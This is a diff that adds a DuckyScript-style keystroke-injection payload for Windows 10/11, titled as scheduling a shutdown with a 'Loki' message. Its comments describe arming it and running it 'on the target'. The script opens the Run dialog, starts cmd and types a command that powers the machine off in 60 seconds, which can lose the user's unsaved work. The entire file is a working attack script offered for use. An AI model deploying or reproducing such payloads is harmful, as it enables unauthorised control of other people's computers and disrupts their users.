@@ -1,0 +1,12 @@
+REM TITLE: Schedules a shutdown in 60 seconds with a Loki message
+REM OS: Windows 10/11
+REM RISK: medium - changes power state
+REM REQUIRES: Run dialog + cmd
+REM USAGE: arm + run on the target
+DELAY 700
+GUI r
+DELAY 800
+STRING cmd
+ENTER
+DELAY 1200
+STRINGLN shutdown /s /t 60 /c "Loki: shutting down in 60 seconds"
